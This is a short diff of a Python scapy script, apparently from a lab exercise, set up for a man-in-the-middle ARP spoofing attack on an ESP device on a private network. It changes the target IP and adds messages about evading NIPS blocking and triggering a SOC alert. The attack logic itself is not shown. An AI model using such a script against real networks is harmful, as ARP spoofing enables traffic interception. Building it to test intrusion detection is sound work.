@@ -5,13 +5,14 @@ import random
 from scapy.all import send, IP, TCP, ARP, getmacbyip 
 
 # --- CONFIGURATION ---
-TARGET_IP = "192.168.137.95"   # <--- VERIFY ESP IP
+TARGET_IP = "192.168.137.221"   # <--- VERIFY ESP IP
 GATEWAY_IP = "192.168.137.1"   # <--- VERIFY GATEWAY IP
 TARGET_PORT = 80               
 
 print(f"--- STARTING MITM (FAST SESSION) ATTACK ON {TARGET_IP} ---")
 print("Strategy: Rapid session rotation to breach NIDS thresholds.")
-print("Resolving MAC Addresses (To stop warnings)...")
+print("Note: As a Layer 2 (ARP) attack, NIPS auto-blocking is bypassed.")
+print("Triggering strict RED SOC Alert via Firebase instead...")
 
 try:
     # CHANGE: Use the correct function name
